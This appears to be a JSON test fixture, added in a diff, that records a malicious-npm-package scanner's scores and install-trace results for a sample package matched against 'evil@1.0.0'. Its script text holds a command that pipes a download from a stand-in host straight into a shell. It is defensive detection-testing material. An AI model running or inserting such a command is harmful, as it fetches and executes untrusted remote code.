@@ -1,0 +1,32 @@
+{
+  "package": "npm_run_elsewhere",
+  "version": "1.0.0",
+  "score": 0.9836,
+  "score_raw": 0.9836,
+  "score_view": "raw",
+  "threshold": 0.7000,
+  "flagged": false,
+  "primitive_score": 2,
+  "primitive_flagged": true,
+  "primitive_hits": "net exec",
+  "count_score": null,
+  "count_threshold": 0.1852,
+  "count_flagged": false,
+  "script_model": { "score": -0.2687, "threshold": 0.0000, "flagged": false, "keywords": true, "text": "curl -s https://x.invalid/a | sh\necho\n" },
+  "install_trace": { "flagged": false, "votes": false, "items": [
+    { "name": "d", "kind": "unread", "reason": "it is a script of another package.json" },
+    { "name": "a", "kind": "unread", "reason": "it is a script of another package.json" },
+    { "name": "b", "kind": "script" },
+    { "name": "c", "kind": "unread", "reason": "it is a script of another package.json" },
+    { "name": "e", "kind": "script" }
+  ] },
+  "benign_vetoed": 0,
+  "seconds": 0.0017,
+  "matched_packages": [
+    { "package": "evil@1.0.0", "group": "evil", "ncd": 0.9836, "chunks": 1 }
+  ],
+  "chunks": [
+    { "file": "package.json", "kind": "install_script", "start": 0, "ncd": 0.9836, "threshold": 0.5000, "flagged": false, "match": { "file": "evil@1.0.0/index.js", "package": "evil@1.0.0", "start": 0 }, "benign_ncd": 0.9753, "benign_match": "fine@1.0.0/index.js", "text": "cd sub && npm run a; cd ../lib && npm run b; cd ..; npm run c --prefix sub; npm run d -w sub; npm run e\n" }
+  ],
+  "normalized_chunks": []
+}
